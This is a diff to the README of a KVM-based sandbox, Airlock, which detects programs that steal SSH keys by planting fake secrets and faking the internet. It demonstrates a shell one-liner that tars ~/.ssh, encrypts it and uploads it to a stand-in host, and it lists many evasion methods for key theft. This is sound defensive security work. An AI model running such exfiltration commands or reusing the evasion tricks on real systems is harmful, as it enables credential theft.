@@ -22,7 +22,22 @@ $ airlock examples/fake_poc.py
 
 That script says it failed. It had already stolen the keys, base64-encoded them and sent them off. The keys were made up for that one run, so finding them in the traffic is proof, not a guess.
 
-The virtual machine is not QEMU or Docker. `vmm.c` is a small hypervisor in about 600 lines of C on top of Linux's KVM. It boots your own installed kernel, freezes it once it is ready, and copies it with `fork()` for each run. The first run takes about 6 seconds because it boots Linux. After that, a run takes about 0.6 seconds from command to finished report (Core Ultra 7 255H).
+Encrypting them first doesn't help. Here the key goes through `tar` and AES with a random password:
+
+```
+$ airlock -- bash -c 'cd ~/.ssh && tar c . | openssl enc -aes-128-ctr -pbkdf2 -k $RANDOM$RANDOM | curl -s --data-binary @- https://drop.example/'
+
+--- what it did ---
+!! sent your ssh key out of the machine, scrambled: with a fake one that is 240000 bytes longer it sent 235521 bytes more
+ ! read /home/user/.ssh/id_rsa (a fake; yours was never there)
+   sent 10405 bytes to drop.example:443
+```
+
+Airlock can't read that message. It copies the frozen machine again, puts a longer fake key in it and runs the program once more. If the program now sends more, in step with the key, the key is what it sends.
+
+I wrote 48 scripts that each steal the key a different way, and Airlock names the key in all 48. Before this version it caught 3 of the first 36. It accused none of 33 harmless scripts, 30 of them written by another model that didn't know how Airlock decides. ([The test](#48-ways-to-steal-a-key))
+
+The virtual machine is not QEMU or Docker. `vmm.c` is a small hypervisor in about 600 lines of C on top of Linux's KVM. It boots your own installed kernel, freezes it once it is ready, and copies it with `fork()` for each run. The first run takes about 6 seconds because it boots Linux. After that, a run takes about 0.2 seconds from command to finished report (Core Ultra 7 255H).
 
 ## Use it
 
@@ -58,9 +73,22 @@ The window is only pixels. The hypervisor copies the guest's screen out of its m
 
 1. **Freeze.** The guest boots, starts its services and writes to one I/O port. The hypervisor saves the CPU state and waits on a socket.
 2. **Fork.** Each run is a `fork()` of that process. Guest memory is copy-on-write, so a copy costs almost nothing until it changes something. Every copy gets new random numbers first; otherwise two runs would make the same keys.
-3. **Fake internet.** Every address in the world routes back into the guest. A small DNS server answers any name, and listeners on common ports record what they are sent. Encrypted connections are opened too: the guest trusts a certificate authority made at boot, so `https://` works and the report sees inside it. Connections to any other port are listed as tried. Nothing reaches your network, because the machine has no network card.
-4. **Watch.** The kernel's tracer reports the files opened, programs started and files deleted by the program and its children.
-5. **Look from outside.** The host also reads the guest's process list straight out of its memory, using the kernel's own type information. If the machine's own list leaves a process out, the report says so.
+3. **Fake internet.** Every address in the world, IPv4 and IPv6, routes back into the guest. A 34-instruction BPF program sits where the kernel looks for a listener and hands every TCP connection and UDP packet to two sockets, so all 65,535 ports answer. Names resolve, mail and file servers play along so a client goes on to send what it came to send, and `https://` opens up because the guest trusts a certificate authority made at boot. Nothing reaches your network, because the machine has no network card.
+4. **Watch.** The kernel's tracer reports the files opened, programs started and files deleted by the program and its children. The fake secrets are watched themselves, so it doesn't matter by which path they are opened.
+5. **Ask again.** If the program opened a secret and sent something, but the secret isn't in it, Airlock runs it in fresh copies with the secret 600, 1,200 and 2,400 bytes longer, and twice with no change to see how much it varies by itself. What it sends has to grow in step. If it doesn't, bigger steps follow, because `tar` pads its output to 10 KB.
+6. **Look from outside.** The host also reads the guest's process list straight out of its memory, using the kernel's own type information. If the machine's own list leaves a process out, the report says so.
+
+## 48 ways to steal a key
+
+`tests/ways_out.py` has them: odd ports, IPv6, UDP, hex and base32 in DNS names, mail and FTP, chunked requests, one letter per request, base85, XOR, AES, and children that wait until their parent is gone.
+
+| | before | now |
+|---|---|---|
+| the first 36, written before the fix | 3 | 36 |
+| 12 more, written to get around the fix | 7 | 12 |
+| harmless scripts accused of stealing, of 33 | 0 | 0 |
+
+I wrote the thefts myself, most of them because I expected them to get through, so 3 of 36 says more about where Airlock was weak than about the average thief. Gemini 4 Hydrogen wrote 30 of the harmless scripts. I added three that open the key and then upload random data of random size, the easiest kind to accuse by mistake. In a simulation of such programs the rule was wrong at most 3 times in 10,000.
 
 ## I attacked it
 
@@ -77,7 +105,10 @@ A sandbox nobody has attacked is a guess, so `tests/hostile_init.py` is a guest 
 | Hiding a process from the report | Seen from outside. |
 | A root process left behind with no parent | Seen from outside. It used to be missed. Fixed. |
 | Hiding a change: setting a file's time back, swapping in a pipe, a 3 GB sparse file | All reported. Setting the time back and the huge file used to work. Fixed. |
-| Sending a secret packed or disguised: tar.gz, zip, xz, base64 twice, XOR, over HTTPS, after 1 MB of padding | Recognised. Only plain text, hex and one layer of base64 were, and `tar cz ~/.ssh \| curl` got past it. Fixed. |
+| Sending a secret packed or disguised: tar.gz, zip, xz, base64 twice, XOR, over HTTPS, after 1 MB of padding | Recognised. |
+| Encrypting it first | Caught by running it again with a longer secret. |
+| Opening the key as `id_rsa` from inside its folder, through `/proc` or through a hard link | Seen. The trace only had the words the program used, so this used to hide it. Fixed. |
+| Blanking its command line to stay in the background unseen | Listed by name. It used to be left out. Fixed. |
 | Waiting until the fake server stops listening: a false `Content-Length`, a second request, a pause of a few seconds | Recorded. The server used to hang up after the first request or 2 quiet seconds, and whatever came next was lost. Now it listens until the run ends. |
 | Sending so much that the report never arrives | Big reports used to crawl over a serial port, and 7 MB was enough to time out. The host now reads them from guest memory. Over 8 MB per connection the report says that part of it went unchecked. |
 | Archives made to blow up when unpacked | Unpacking stops at 64 MB and 300 pieces. |
@@ -91,8 +122,9 @@ A sandbox nobody has attacked is a guess, so `tests/hostile_init.py` is a guest 
 - **Don't use it for live malware.** A bug in KVM itself would get past everything here, and I am one person testing my own code.
 - A program that becomes root inside the guest can lie in most of the report. Two things it can't fake are the outside process list and, as long as it uses the fake network, what left the machine.
 - A program can notice it is in Airlock and behave.
-- The fake internet answers only 16 common TCP ports and DNS. Other TCP ports are named in the report but not answered, and other UDP traffic isn't shown. A program that accepts only its own certificate won't talk to it, so you see where it connected and not what it wanted to send. A script that downloads a second stage gets a dummy page instead, so you see the attempt and not what would have come next.
-- Secrets are recognised through common archives and encodings and one-byte XOR. Real encryption inside the message hides them, but the report still shows how much was sent and where.
+- A program that accepts only its own certificate won't talk to the fake internet, so you see where it connected and not what it wanted to send. A script that downloads a second stage gets a dummy page instead, so you see the attempt and not what would have come next.
+- Running it again shows nothing if the program always sends the same amount, for example by padding every message to one size. The report still shows that it opened the key, how much it sent and where.
+- A program that opens a secret and sends something is run 5 to 32 more times, all inside the machine. That usually adds under a second. A program that is slow itself takes longer.
 - No Windows programs, and no GPU or sound.
 
 [MIT licence](LICENSE).
